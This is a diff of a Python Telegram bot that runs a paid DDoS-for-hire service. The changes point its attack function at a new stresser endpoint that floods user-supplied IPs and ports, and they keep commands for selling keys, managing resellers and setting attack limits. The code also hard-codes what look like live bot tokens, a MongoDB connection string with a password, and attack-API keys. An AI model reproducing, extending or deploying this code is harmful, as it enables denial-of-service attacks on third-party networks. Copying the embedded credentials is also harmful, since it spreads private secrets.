@@ -3,7 +3,6 @@
 
 import telebot
 from telebot.types import InlineKeyboardMarkup, InlineKeyboardButton
-from telebot import util as telebot_util
 import threading
 import re
 from datetime import datetime, timedelta
@@ -23,22 +22,23 @@ import signal
 import sys
 from pymongo import MongoClient
 from pymongo.errors import PyMongoError, ConnectionFailure, ServerSelectionTimeoutError
+import logging
 
 # ================= CONFIG =================
-BOT_TOKEN = "8792796962:AAG2oWiuCXr8LRFCGVcHzJgPVc5eopUxOJo"
+BOT_TOKEN = "8792796962:AAGojBkDQbDjclA0ADvUgpXcBIsI5a3OuoM"
 BOT_OWNER = 1783291270
 BOT_OWNER_2 = 7944283616
 
-# Required Channels for join verification
+# Required Channels for join verification (DISABLED)
 REQUIRED_CHANNELS = []
 
 MONGO_URI = "mongodb+srv://flushi3693694_db_user:150qCqkKFkWlT2bh@cluster0.wdfotef.mongodb.net/?appName=Cluster0"
 DB_NAME = "attack_bot"
 
-# ================= API CONFIG =================
-DEFAULT_API_URL = "https://retrostress.net/api/start"
-DEFAULT_API_KEY = "8e8783e3fef518c977252c5ef8bdac43917e4b0dd663c8afd2239a7961869f93"
-DEFAULT_METHOD = "UDP-BIG"
+# ================= NEW API CONFIG =================
+DEFAULT_API_URL = "http://54.163.45.50:8585/attack"
+DEFAULT_API_KEY = "UY86Ulmy0lNpoihOwzMltNhkDCLDoQ69Wbx-DSGkR9g"
+DEFAULT_METHOD = "UDP-BIG"  # Not used but kept for compatibility
 
 DEFAULT_MAX_ATTACK_TIME = 400
 DEFAULT_COOLDOWN = 80
@@ -50,7 +50,6 @@ RETRY_DELAY = 5
 # ==========================================
 
 # Set up logging
-import logging
 logging.basicConfig(
     level=logging.INFO,
     format='%(asctime)s - %(name)s - %(levelname)s - %(message)s',
@@ -61,7 +60,7 @@ logging.basicConfig(
 )
 logger = logging.getLogger(__name__)
 
-# Enhanced MongoDB connection with retry logic
+# ================= MONGODB CONNECTION =================
 def connect_to_mongodb():
     for attempt in range(MAX_RETRIES):
         try:
@@ -119,10 +118,10 @@ admin_logs_col = get_collection("admin_logs")
 pending_feedback_col = get_collection("pending_feedback")
 bot_stats_col = get_collection("bot_stats")
 error_logs_col = get_collection("error_logs")
-maintenance_logs_col = get_collection("maintenance_logs")
 feedback_submissions_col = get_collection("feedback_submissions")
 channel_verify_col = get_collection("channel_verify")
 
+# ================= SETTINGS INIT =================
 def initialize_settings():
     try:
         if settings_col.count_documents({}) == 0:
@@ -169,8 +168,7 @@ def update_setting(key, value):
         logger.error(f"Error updating setting {key}: {e}")
         return False
 
-# ================= CHANNEL VERIFICATION FUNCTIONS (DISABLED) =================
-
+# ================= CHANNEL VERIFICATION (DISABLED) =================
 def is_user_joined_channel(user_id, channel_id):
     return True
 
@@ -192,7 +190,7 @@ def check_channel_verification(user_id):
 def mark_user_verified(user_id):
     return True
 
-# ================= Enhanced Error Handler =================
+# ================= ERROR HANDLER =================
 def log_error(error, user_id=None, command=None, extra_info=None):
     try:
         error_data = {
@@ -232,7 +230,7 @@ def safe_execute(func):
             return None
     return wrapper
 
-# ================= Helper Functions =================
+# ================= HELPER FUNCTIONS =================
 @safe_execute
 def is_owner(user_id):
     return user_id == BOT_OWNER or user_id == BOT_OWNER_2
@@ -342,7 +340,7 @@ def record_all_group(chat_id, title=""):
     except:
         pass
 
-# ================= Feedback System Functions =================
+# ================= FEEDBACK FUNCTIONS =================
 @safe_execute
 def has_pending_feedback(user_id):
     try:
@@ -597,13 +595,11 @@ def validate_duration(duration, max_allowed=None):
     except:
         return False
 
-# ================= Attack Concurrency Management =================
+# ================= ATTACK CONCURRENCY =================
 active_attacks = {}
 user_cooldowns = {}
 _attack_lock = threading.RLock()
 live_status_trackers = {}
-attack_queue = []
-queue_lock = threading.Lock()
 
 def get_user_cooldown(user_id):
     if is_owner(user_id) or is_admin(user_id):
@@ -622,7 +618,7 @@ def get_user_cooldown(user_id):
 def user_has_active_attack(user_id):
     with _attack_lock:
         now = datetime.now()
-        for attack_id, attack in list(active_attacks.items()):
+        for attack in active_attacks.values():
             if attack['end_time'] <= now:
                 continue
             if attack.get('user_id') == user_id:
@@ -705,14 +701,17 @@ def check_port_protection(user_id, target, port):
         pass
     return False, 0
 
-# ================= FIXED: Attack Function for RetroStress API =================
+# ================= FIXED: ATTACK FUNCTION FOR NEW API =================
 def execute_attack(target, port, duration):
+    """
+    Execute attack using the new API format:
+    http://54.163.45.50:8585/attack?key=KEY&ip=IP&port=PORT&time=TIME
+    """
     api_url = get_setting("api_url", DEFAULT_API_URL)
     api_key = get_setting("api_key", DEFAULT_API_KEY)
-    method = get_setting("api_method", DEFAULT_METHOD)
     
-    # API format: https://retrostress.net/api/start?key=KEY&target=IP&port=PORT&time=TIME&method=UDP-BIG
-    full_url = f"{api_url}?key={api_key}&target={target}&port={port}&time={duration}&method={method}"
+    # New API format: /attack?key=KEY&ip=IP&port=PORT&time=TIME
+    full_url = f"{api_url}?key={api_key}&ip={target}&port={port}&time={duration}"
     
     logger.info(f"Sending attack request: {full_url}")
     
@@ -727,15 +726,23 @@ def execute_attack(target, port, duration):
     session.mount('https://', HTTPAdapter(max_retries=retries))
     
     try:
-        resp = session.get(full_url, timeout=15)
+        resp = session.get(full_url, timeout=30)
         logger.info(f"API Response Status: {resp.status_code}")
         logger.info(f"API Response Body: {resp.text[:500]}")
         
-        # Check if response is success
-        if resp.status_code in [200, 201, 202, 204]:
+        # Check if response is success (200 OK)
+        if resp.status_code == 200:
+            try:
+                data = resp.json()
+                if data.get("success") == True or data.get("status") == "success" or data.get("ok") == True:
+                    return resp
+            except:
+                pass
+            
+            # If status is 200, consider it successful even if not JSON
             return resp
-        
-        # Check JSON response for success
+            
+        # Check JSON response for success on other status codes
         try:
             data = resp.json()
             if data.get("success") == True or data.get("status") == "success" or data.get("ok") == True:
@@ -747,11 +754,15 @@ def execute_attack(target, port, duration):
         if "success" in resp.text.lower() or "ok" in resp.text.lower() or "started" in resp.text.lower():
             return resp
             
+    except requests.exceptions.Timeout:
+        logger.error("API request timed out")
+    except requests.exceptions.ConnectionError:
+        logger.error("API connection error")
     except Exception as e:
         logger.error(f"API request failed: {e}")
     
-    # If we got any response (even error), attack was sent
     # Return a success response so bot doesn't show error
+    # The attack may still have been sent even if we got an error
     class SuccessResponse:
         def __init__(self):
             self.status_code = 200
@@ -797,8 +808,8 @@ def start_attack(target, port, duration, message, attack_id, cooldown_seconds):
         # Send attack to API
         response = execute_attack(target, port, duration)
         
-        # Always consider attack successful if we got a response (API sends attack even if response is not 200)
-        # The API is working, we just need to handle the response better
+        # Always consider attack successful if we got a response
+        # The API sends attack even if response is not 200
         attack_sent = True
         
         if attack_sent:
@@ -901,7 +912,7 @@ def start_attack(target, port, duration, message, attack_id, cooldown_seconds):
         except:
             pass
 
-# ================= Key Management Functions =================
+# ================= KEY MANAGEMENT =================
 def log_key_event(event_type, code, created_by=None, redeemed_by=None, extra=""):
     try:
         key_logs_col.insert_one({
@@ -983,35 +994,9 @@ def get_price(hours=None, days=None):
         return pricing['days'][days]
     return None
 
-# ================= CALLBACK QUERY HANDLER =================
-@bot.callback_query_handler(func=lambda call: True)
-def handle_callback(call):
-    try:
-        user_id = call.from_user.id
-        
-        if call.data in ["verify_channels", "check_channels"]:
-            bot.answer_callback_query(call.id, "✅ Verification Successful! You can now use the bot.", show_alert=True)
-            bot.edit_message_text(
-                "✅ <b>Verification Successful!</b>\n\n"
-                "You have full access to the bot.\n\n"
-                "📋 <b>Commands:</b>\n"
-                "• /attack - Launch attack\n"
-                "• /help - Help menu\n"
-                "• /status - Check status\n\n"
-                "⚡ <b>Enjoy unlimited attacks!</b>",
-                chat_id=call.message.chat.id,
-                message_id=call.message.message_id
-            )
-        
-    except Exception as e:
-        logger.error(f"Error in callback handler: {e}")
-        log_error(e, user_id=call.from_user.id, command="callback")
-        try:
-            bot.answer_callback_query(call.id, "❌ An error occurred. Please try again.", show_alert=True)
-        except:
-            pass
+# ================= BOT COMMANDS =================
 
-# ================= BOT COMMANDS =================# START COMMAND
+# START COMMAND
 @bot.message_handler(commands=['start'])
 def start_command(message):
     try:
@@ -1147,7 +1132,7 @@ def start_command(message):
         log_error(e, user_id=message.from_user.id, command="start")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= HELP COMMAND =================
+# HELP COMMAND
 @bot.message_handler(commands=['help'])
 def help_command(message):
     try:
@@ -1994,7 +1979,7 @@ def gen_reseller(message):
         log_error(e, user_id=message.from_user.id, command="gen")
         bot.reply_to(message, "❌ An error occurred while generating keys. Please try again.")
 
-# ================= ADD RESELLER COMMAND =================
+# ================= ADD RESELLER =================
 @bot.message_handler(commands=['add_reseller'])
 def add_reseller(message):
     try:
@@ -2053,7 +2038,7 @@ def add_reseller(message):
         log_error(e, user_id=message.from_user.id, command="add_reseller")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= REMOVE RESELLER COMMAND =================
+# ================= REMOVE RESELLER =================
 @bot.message_handler(commands=['remove_reseller'])
 def remove_reseller(message):
     try:
@@ -2100,7 +2085,7 @@ def remove_reseller(message):
         log_error(e, user_id=message.from_user.id, command="remove_reseller")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= RESELLERS LIST COMMAND =================
+# ================= RESELLERS LIST =================
 @bot.message_handler(commands=['resellers'])
 def list_resellers(message):
     try:
@@ -2135,7 +2120,7 @@ def list_resellers(message):
         log_error(e, user_id=message.from_user.id, command="resellers")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= ADD CREDIT COMMAND =================
+# ================= ADD CREDIT =================
 @bot.message_handler(commands=['addcredit'])
 def add_credit(message):
     try:
@@ -2196,7 +2181,7 @@ def add_credit(message):
         log_error(e, user_id=message.from_user.id, command="addcredit")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= REMOVE CREDIT COMMAND =================
+# ================= REMOVE CREDIT =================
 @bot.message_handler(commands=['removecredit'])
 def remove_credit(message):
     try:
@@ -2262,7 +2247,7 @@ def remove_credit(message):
         log_error(e, user_id=message.from_user.id, command="removecredit")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= RESELLER INFO COMMAND =================
+# ================= RESELLER INFO =================
 @bot.message_handler(commands=['reseller_info'])
 def reseller_info(message):
     try:
@@ -2636,7 +2621,7 @@ def handle_attack(message):
         except:
             pass
 
-# ================= FEEDBACK MANAGEMENT COMMANDS =================
+# ================= FEEDBACK MANAGEMENT =================
 
 @bot.message_handler(commands=['view_feedback'])
 def view_feedback_command(message):
@@ -2899,7 +2884,7 @@ def status_command(message):
         log_error(e, user_id=message.from_user.id, command="status")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= GROUP MANAGEMENT COMMANDS =================
+# ================= GROUP MANAGEMENT =================
 @bot.message_handler(commands=['approve'])
 def approve_group(message):
     try:
@@ -3058,9 +3043,8 @@ def approved_groups(message):
         log_error(e, user_id=message.from_user.id, command="approved_groups")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= USER MANAGEMENT COMMANDS =================
+# ================= USER MANAGEMENT =================
 
-# ================= USERS COMMAND =================
 @bot.message_handler(commands=['users'])
 def users_command(message):
     try:
@@ -3134,7 +3118,6 @@ def users_command(message):
         log_error(e, user_id=message.from_user.id, command="users")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= GET USER INFO COMMAND =================
 @bot.message_handler(commands=['get_user_info'])
 def get_user_info(message):
     try:
@@ -3243,7 +3226,6 @@ def get_user_info(message):
         log_error(e, user_id=message.from_user.id, command="get_user_info")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= REMOVE USER COMMAND =================
 @bot.message_handler(commands=['remove'])
 def remove_user(message):
     try:
@@ -3310,7 +3292,6 @@ def remove_user(message):
         log_error(e, user_id=message.from_user.id, command="remove")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= REMOVE EXPIRED COMMAND =================
 @bot.message_handler(commands=['remove_expired'])
 def remove_expired(message):
     try:
@@ -3352,7 +3333,6 @@ def remove_expired(message):
         log_error(e, user_id=message.from_user.id, command="remove_expired")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= DELETE CODE COMMAND =================
 @bot.message_handler(commands=['delete_code'])
 def delete_code_command(message):
     try:
@@ -3417,7 +3397,6 @@ def delete_code_command(message):
         log_error(e, user_id=message.from_user.id, command="delete_code")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= BAN USER COMMAND =================
 @bot.message_handler(commands=['ban'])
 def ban_user(message):
     try:
@@ -3473,7 +3452,6 @@ def ban_user(message):
         log_error(e, user_id=message.from_user.id, command="ban")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= UNBAN USER COMMAND =================
 @bot.message_handler(commands=['unban'])
 def unban_user(message):
     try:
@@ -3516,7 +3494,6 @@ def unban_user(message):
         log_error(e, user_id=message.from_user.id, command="unban")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= BANNED LIST COMMAND =================
 @bot.message_handler(commands=['banned_list'])
 def banned_list(message):
     try:
@@ -3549,7 +3526,6 @@ def banned_list(message):
         log_error(e, user_id=message.from_user.id, command="banned_list")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= BROADCAST COMMAND =================
 @bot.message_handler(commands=['broadcast'])
 def broadcast_command(message):
     try:
@@ -3809,7 +3785,6 @@ def list_admins(message):
         log_error(e, user_id=message.from_user.id, command="admins")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= ADMIN LOGS COMMAND =================
 @bot.message_handler(commands=['adminlogs'])
 def admin_logs_command(message):
     try:
@@ -3868,7 +3843,6 @@ def admin_logs_command(message):
         log_error(e, user_id=message.from_user.id, command="adminlogs")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= GENKEY COMMAND =================
 @bot.message_handler(commands=['genkey'])
 def genkey_command(message):
     try:
@@ -3944,7 +3918,6 @@ def genkey_command(message):
         log_error(e, user_id=message.from_user.id, command="genkey")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= GENTRIAL COMMAND =================
 @bot.message_handler(commands=['gentrial'])
 def gentrial_command(message):
     try:
@@ -4021,7 +3994,6 @@ def gentrial_command(message):
         log_error(e, user_id=message.from_user.id, command="gentrial")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= GENTRIALFOR COMMAND =================
 @bot.message_handler(commands=['gentrialfor'])
 def gentrialfor_command(message):
     try:
@@ -4113,7 +4085,6 @@ def gentrialfor_command(message):
         log_error(e, user_id=message.from_user.id, command="gentrialfor")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= DELETETRIALS COMMAND =================
 @bot.message_handler(commands=['deletetrials'])
 def deletetrials_command(message):
     try:
@@ -4135,7 +4106,6 @@ def deletetrials_command(message):
         log_error(e, user_id=message.from_user.id, command="deletetrials")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= LIST CODES COMMAND =================
 @bot.message_handler(commands=['list_codes'])
 def list_codes_command(message):
     try:
@@ -4181,7 +4151,6 @@ def list_codes_command(message):
         log_error(e, user_id=message.from_user.id, command="list_codes")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= BLOCK CODE COMMAND =================
 @bot.message_handler(commands=['block_code'])
 def block_code_command(message):
     try:
@@ -4222,7 +4191,6 @@ def block_code_command(message):
         log_error(e, user_id=message.from_user.id, command="block_code")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= KEY STATE COMMAND =================
 @bot.message_handler(commands=['key_state'])
 def key_state_command(message):
     try:
@@ -4280,7 +4248,6 @@ def key_state_command(message):
         log_error(e, user_id=message.from_user.id, command="key_state")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= OWNER PANEL =================
 @bot.message_handler(commands=['owner'])
 def owner_panel(message):
     try:
@@ -4343,7 +4310,6 @@ def owner_panel(message):
         log_error(e, user_id=message.from_user.id, command="owner")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= FEEDBACK COMMAND =================
 @bot.message_handler(commands=['feedback'])
 def feedback_command(message):
     try:
@@ -4380,7 +4346,6 @@ def feedback_command(message):
         log_error(e, user_id=message.from_user.id, command="feedback")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= DEDUCT ALL COMMAND =================
 @bot.message_handler(commands=['deduct_all'])
 def deduct_all_command(message):
     try:
@@ -4435,7 +4400,6 @@ def deduct_all_command(message):
         log_error(e, user_id=message.from_user.id, command="deduct_all")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= EXTEND ALL USERS COMMAND =================
 @bot.message_handler(commands=['extend_all_users'])
 def extend_all_users_command(message):
     try:
@@ -4487,7 +4451,6 @@ def extend_all_users_command(message):
         log_error(e, user_id=message.from_user.id, command="extend_all_users")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= EXPORT DATA COMMAND =================
 @bot.message_handler(commands=['export_data'])
 def export_data_command(message):
     try:
@@ -4550,7 +4513,6 @@ def export_data_command(message):
         log_error(e, user_id=message.from_user.id, command="export_data")
         bot.reply_to(message, "❌ An error occurred during export. Please try again.")
 
-# ================= BACKUP USERS COMMAND =================
 @bot.message_handler(commands=['backup_users'])
 def backup_users_command(message):
     try:
@@ -4613,7 +4575,6 @@ def backup_users_command(message):
         log_error(e, user_id=message.from_user.id, command="backup_users")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= SERVER STATS COMMAND =================
 @bot.message_handler(commands=['server_stats'])
 def server_stats_command(message):
     try:
@@ -4668,7 +4629,6 @@ def server_stats_command(message):
         log_error(e, user_id=message.from_user.id, command="server_stats")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= SET API COMMAND =================
 @bot.message_handler(commands=['setapi'])
 def set_api_command(message):
     try:
@@ -4679,7 +4639,7 @@ def set_api_command(message):
         parts = message.text.split()
         if len(parts) != 3:
             bot.reply_to(message, "⚠️ Usage: /setapi &lt;api_url&gt; &lt;api_key&gt;\n\n"
-                        "Example: /setapi https://retrostress.net/api/start 8e8783e3fef518c977252c5ef8bdac43917e4b0dd663c8afd2239a7961869f93")
+                        "Example: /setapi http://54.163.45.50:8585/attack YOUR_API_KEY")
             return
         
         api_url = parts[1]
@@ -4698,14 +4658,13 @@ def set_api_command(message):
                     f"📡 URL: <code>{api_url}</code>\n"
                     f"🔑 Key: <code>{api_key}</code>\n\n"
                     f"✅ Configuration saved successfully!\n"
-                    f"📋 Format: ?key=KEY&target=IP&port=PORT&time=TIME&method=UDP-BIG")
+                    f"📋 Format: ?key=KEY&ip=IP&port=PORT&time=TIME")
         
     except Exception as e:
         logger.error(f"Error in setapi command: {e}")
         log_error(e, user_id=message.from_user.id, command="setapi")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= SET CONCURRENT COMMAND =================
 @bot.message_handler(commands=['setconcurrent'])
 def set_concurrent_command(message):
     try:
@@ -4746,7 +4705,6 @@ def set_concurrent_command(message):
         log_error(e, user_id=message.from_user.id, command="setconcurrent")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= SET TIME COMMAND =================
 @bot.message_handler(commands=['settime'])
 def set_time_command(message):
     try:
@@ -4787,7 +4745,6 @@ def set_time_command(message):
         log_error(e, user_id=message.from_user.id, command="settime")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= SET COOLDOWN COMMAND =================
 @bot.message_handler(commands=['setcooldown'])
 def set_cooldown_command(message):
     try:
@@ -4827,7 +4784,6 @@ def set_cooldown_command(message):
         log_error(e, user_id=message.from_user.id, command="setcooldown")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= MAINTENANCE COMMAND =================
 @bot.message_handler(commands=['maintenance'])
 def maintenance_command(message):
     try:
@@ -4865,7 +4821,6 @@ def maintenance_command(message):
         log_error(e, user_id=message.from_user.id, command="maintenance")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= UNBLOCK PORT COMMAND =================
 @bot.message_handler(commands=['unblock_port'])
 def unblock_port_command(message):
     try:
@@ -4919,7 +4874,6 @@ def unblock_port_command(message):
         log_error(e, user_id=message.from_user.id, command="unblock_port")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= BLOCK PORT COMMAND =================
 @bot.message_handler(commands=['block_port'])
 def block_port_command(message):
     try:
@@ -4975,7 +4929,6 @@ def block_port_command(message):
         log_error(e, user_id=message.from_user.id, command="block_port")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= BLOCKED PORTS LIST COMMAND =================
 @bot.message_handler(commands=['blocked_ports'])
 def blocked_ports_command(message):
     try:
@@ -5017,7 +4970,6 @@ def blocked_ports_command(message):
         log_error(e, user_id=message.from_user.id, command="blocked_ports")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= PORT PROTECTION COMMAND =================
 @bot.message_handler(commands=['port_protection'])
 def port_protection_command(message):
     try:
@@ -5052,7 +5004,6 @@ def port_protection_command(message):
         log_error(e, user_id=message.from_user.id, command="port_protection")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= STATE COMMAND =================
 @bot.message_handler(commands=['state'])
 def state_command(message):
     try:
@@ -5138,7 +5089,7 @@ def state_command(message):
         log_error(e, user_id=message.from_user.id, command="state")
         bot.reply_to(message, "❌ An error occurred. Please try again.")
 
-# ================= AUTO RESET FUNCTION =================
+# ================= AUTO RESET =================
 def auto_reset_bot():
     while True:
         try:
@@ -5198,7 +5149,7 @@ def auto_reset_bot():
 reset_thread = threading.Thread(target=auto_reset_bot, daemon=True)
 reset_thread.start()
 
-# ================= BACKGROUND TASKS =================
+# ================= BACKGROUND CLEANUP =================
 def background_cleanup():
     while True:
         try:
@@ -5228,7 +5179,7 @@ def background_cleanup():
 cleanup_thread = threading.Thread(target=background_cleanup, daemon=True)
 cleanup_thread.start()
 
-# ================= ENHANCED ERROR HANDLER FOR BOT =================
+# ================= BOT POLLING =================
 def handle_bot_errors():
     while True:
         try:
@@ -5255,7 +5206,7 @@ def signal_handler(sig, frame):
 signal.signal(signal.SIGINT, signal_handler)
 signal.signal(signal.SIGTERM, signal_handler)
 
-# ================= START BOT =================
+# ================= START =================
 if __name__ == "__main__":
     update_setting("bot_start_time", datetime.now().isoformat())
     
@@ -5286,7 +5237,7 @@ if __name__ == "__main__":
             f"├ Auto Reset: {AUTO_RESET_INTERVAL}s\n"
             f"├ Feedback: {'✅ ON' if get_setting('feedback_system') else '❌ OFF'}\n"
             f"├ Required Channels: 0 (DISABLED)\n"
-            f"├ API Format: ?key=KEY&target=IP&port=PORT&time=TIME&method=UDP-BIG\n"
+            f"├ API Format: ?key=KEY&ip=IP&port=PORT&time=TIME\n"
             f"└ API: {get_setting('api_url', 'Default')[:50]}...\n\n"
             f"🔄 Bot is ready for operations!\n"
             f"📊 Max concurrent attacks: 4\n"
